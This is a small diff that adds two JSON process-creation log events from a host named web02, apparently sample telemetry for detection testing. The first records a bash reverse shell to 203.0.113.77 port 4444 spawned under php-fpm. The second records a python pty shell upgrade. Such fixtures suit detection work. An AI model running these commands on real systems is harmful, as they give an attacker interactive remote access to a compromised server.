@@ -1,0 +1,2 @@
+{"timestamp": "2026-12-01T09:34:30Z", "host": "web02", "event_id": 1, "user": "www-data", "image": "/usr/bin/bash", "command_line": "bash -c 'bash -i >& /dev/tcp/203.0.113.77/4444 0>&1'", "parent_image": "/usr/sbin/php-fpm8.3"}
+{"timestamp": "2026-12-01T09:35:10Z", "host": "web02", "event_id": 1, "user": "www-data", "image": "/usr/bin/python3", "command_line": "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'", "parent_image": "/usr/bin/bash"}
